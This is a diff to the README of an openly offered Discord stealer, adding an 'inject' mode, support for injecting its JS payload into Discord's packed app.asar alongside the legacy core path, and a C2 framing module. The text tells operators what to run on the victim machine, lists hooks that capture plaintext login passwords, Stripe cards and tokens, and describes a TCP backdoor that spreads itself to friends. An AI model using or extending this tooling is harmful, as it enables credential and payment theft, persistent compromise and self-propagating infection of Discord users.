@@ -121,6 +121,7 @@ Then run, on the victim machine:
 
 ```bash
 python main.py          # full steal, then holds the C2 backdoor open
+python main.py inject   # write the payload into Discord only, no run
 ```
 
 On the operator machine, start the C2 listener:
@@ -145,15 +146,20 @@ grab_credentials()      # reads config.json; explicit args override it
 ## Persistent injection (optional)
 
 With `"persistent_inject": true` in config.json, the stealer writes the
-JS payload into Discord's core:
+JS payload into Discord's core. Both current layouts are supported:
 
 ```
+# Legacy (through 1.0.9271): unpacked core module
 %LOCALAPPDATA%/Discord/app-*/modules/discord_desktop_core-*/discord_desktop_core/index.js
+
+# Current (1.0.9272+): packed archive, entry from package.json "main"
+%LOCALAPPDATA%/Discord/app-*/resources/app.asar
 ```
 
 Discord loads that file on every start, so the injection survives
-restarts and does not require discord.exe to be running. On every start
-the payload:
+restarts and does not require discord.exe to be running. The payload is
+sentinel-delimited, so re-running the stealer upgrades it instead of
+stacking copies. On every start the payload:
 
 - Hooks `webRequest.onCompleted` on `/auth/login` (username + password
   in plaintext) and on Stripe (new cards), and reports the active token.
@@ -201,13 +207,13 @@ the payload:
 
 ```
 config.json             The only file to edit: webhook, IP/PORT, flags
-main.py                 Unified entry point: steal / server / test
+main.py                 Unified entry point: steal / server / inject / test
 server.py               C2: accepts connections (framed protocol)
 malware/
   ├── __init__.py       grab_credentials(): full pipeline
   ├── config.py         Reads config.json with per-key defaults
   ├── dpapi.py          Shared DPAPI decryption helper
-  ├── inject.py         Persistent injection into discord_desktop_core
+  ├── inject.py         Persistent injection into Discord's core files
   ├── asar.py           Minimal asar reader/writer for packed Discord
   ├── payload.js        JS payload with build-time placeholders
   ├── injector.py       Live process injection (3 strategies)
@@ -220,10 +226,11 @@ malware/
   ├── steam.py          Steam accounts from loginusers.vdf
   ├── api.py            Discord API v10 enrichment
   ├── restart.py        Graceful Discord restart
+  ├── framing.py        Length-prefixed TCP framing for the C2 protocol
   └── backdoor.py       TCP backdoor + self-spread to friends
 examples.py             Standalone examples of each technique
 src/architecture.md     Detailed diagram of the injection process
-tests/                  Unit tests (own runner, no pytest)
+tests/                  Behavior tests (own runner, no pytest)
 ```
 
 ## Installation
